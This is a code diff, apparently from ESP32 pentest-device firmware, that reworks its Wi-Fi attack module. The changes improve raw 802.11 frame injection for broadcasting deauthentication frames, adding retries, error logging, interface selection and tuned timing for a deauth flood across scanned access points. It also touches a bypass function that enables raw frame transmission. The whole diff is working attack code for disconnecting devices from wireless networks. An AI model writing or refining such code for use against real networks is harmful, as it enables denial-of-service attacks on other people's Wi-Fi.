@@ -29,6 +29,12 @@ const uint8_t _default_target[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
 
 std::vector<wifi_ap_record_t> ap_records;
 
+static const uint8_t RAW_TX_REPETITIONS = 3;
+static const uint8_t DEAUTH_FLOOD_BURST_PER_AP = 16;
+static const TickType_t RAW_TX_INTER_FRAME_DELAY = pdMS_TO_TICKS(2);
+static const TickType_t RAW_TX_NO_MEM_BACKOFF = pdMS_TO_TICKS(8);
+static const TickType_t DEAUTH_FLOOD_AP_GAP = pdMS_TO_TICKS(10);
+
 /**
  * @brief Decomplied function that overrides original one at compilation time.
  *
@@ -153,13 +159,47 @@ void resetGlobalState() {
 ** Function: send_raw_frame
 ** @brief: Broadcasts deauth frames
 ***************************************************************************************/
+static wifi_interface_t get_raw_tx_interface() {
+    return WiFi.getMode() == WIFI_MODE_STA ? WIFI_IF_STA : WIFI_IF_AP;
+}
+
+static void log_raw_tx_error(esp_err_t err, wifi_interface_t ifx) {
+    if (err == ESP_OK) { return; }
+
+    static esp_err_t lastErr = ESP_OK;
+    static uint32_t lastLog = 0;
+    uint32_t now = millis();
+    if (err == lastErr && now - lastLog < 2000) { return; }
+
+    Serial.printf(
+        "[WIFI_ATK] esp_wifi_80211_tx(%s) failed: %s (%d)\n",
+        ifx == WIFI_IF_STA ? "STA" : "AP",
+        esp_err_to_name(err),
+        (int)err
+    );
+    lastErr = err;
+    lastLog = now;
+}
+
+static esp_err_t send_raw_frame_once(wifi_interface_t ifx, const uint8_t *frame_buffer, int size) {
+    esp_err_t err = esp_wifi_80211_tx(ifx, frame_buffer, size, false);
+    if (err == ESP_ERR_NO_MEM) {
+        vTaskDelay(RAW_TX_NO_MEM_BACKOFF);
+        err = esp_wifi_80211_tx(ifx, frame_buffer, size, false);
+    }
+
+    log_raw_tx_error(err, ifx);
+    if (err == ESP_ERR_NO_MEM) { vTaskDelay(RAW_TX_NO_MEM_BACKOFF); }
+    return err;
+}
+
 void send_raw_frame(const uint8_t *frame_buffer, int size) {
-    esp_wifi_80211_tx(WIFI_IF_AP, frame_buffer, size, false);
-    vTaskDelay(1 / portTICK_RATE_MS);
-    esp_wifi_80211_tx(WIFI_IF_AP, frame_buffer, size, false);
-    vTaskDelay(1 / portTICK_PERIOD_MS);
-    esp_wifi_80211_tx(WIFI_IF_AP, frame_buffer, size, false);
-    vTaskDelay(1 / portTICK_PERIOD_MS);
+    wifi_interface_t ifx = get_raw_tx_interface();
+
+    for (uint8_t i = 0; i < RAW_TX_REPETITIONS; i++) {
+        send_raw_frame_once(ifx, frame_buffer, size);
+        vTaskDelay(RAW_TX_INTER_FRAME_DELAY);
+    }
 }
 
 /***************************************************************************************
@@ -182,7 +222,9 @@ void wsl_bypasser_send_raw_frame(const wifi_ap_record_t *ap_record, uint8_t chan
 
     esp_err_t err;
     err = esp_wifi_set_channel(chan, WIFI_SECOND_CHAN_NONE);
-    if (err != ESP_OK) Serial.println("Error changing channel");
+    if (err != ESP_OK) {
+        Serial.printf("Error changing channel to %u: %s (%d)\n", chan, esp_err_to_name(err), (int)err);
+    }
     vTaskDelay(50 / portTICK_PERIOD_MS);
     memcpy(&deauth_frame[4], target, 6); // Client MAC Address for Station Deauth
     memcpy(&deauth_frame[10], ap_record->bssid, 6);
@@ -224,23 +266,19 @@ void wifi_atk_info(String tssid, String mac, uint8_t channel) {
 bool wifi_atk_setWifi() {
     checkHeap("Wifi atk start");
 
-    if (WiFi.getMode() != WIFI_MODE_NULL) { return true; }
+    if (WiFi.getMode() == WIFI_MODE_NULL) {
+        wifi_complete_cleanup();
+        delay(100);
+    }
 
-    wifi_complete_cleanup();
-    delay(100);
-
-    if (WiFi.getMode() != WIFI_MODE_APSTA) {
-        if (!WiFi.mode(WIFI_MODE_APSTA)) {
-            displayError("Failed starting WIFI", true);
-            return false;
-        }
+    if (WiFi.status() == WL_CONNECTED) {
+        WiFi.disconnect(false, false);
         vTaskDelay(pdMS_TO_TICKS(100));
     }
 
-    if (WiFi.softAPSSID() != bruceConfig.wifiAp.ssid && WiFi.softAPSSID() != WIFI_ATK_NAME) {
-        uint8_t randomChannel = random(1, 12);
-        if (!WiFi.softAP(WIFI_ATK_NAME, emptyString, randomChannel, 1, 4, false)) {
-            displayError("Failed starting  AP Attacker", true);
+    if (WiFi.getMode() != WIFI_MODE_STA) {
+        if (!WiFi.mode(WIFI_MODE_STA)) {
+            displayError("Failed starting WIFI", true);
             return false;
         }
         vTaskDelay(pdMS_TO_TICKS(100));
@@ -410,11 +448,12 @@ ScanNets:
             ); // Sets channel to the same AP
             tft.setCursor(10, tftHeight - 45);
             tft.println("Channel " + String(record.primary) + "    ");
-            for (int i = 0; i < 100; i++) {
+            for (int i = 0; i < DEAUTH_FLOOD_BURST_PER_AP; i++) {
                 send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
-                count += 3;
+                count += RAW_TX_REPETITIONS;
                 if (EscPress) break;
             }
+            vTaskDelay(DEAUTH_FLOOD_AP_GAP);
             if (EscPress) break;
         }
         // Update counter every 2 seconds
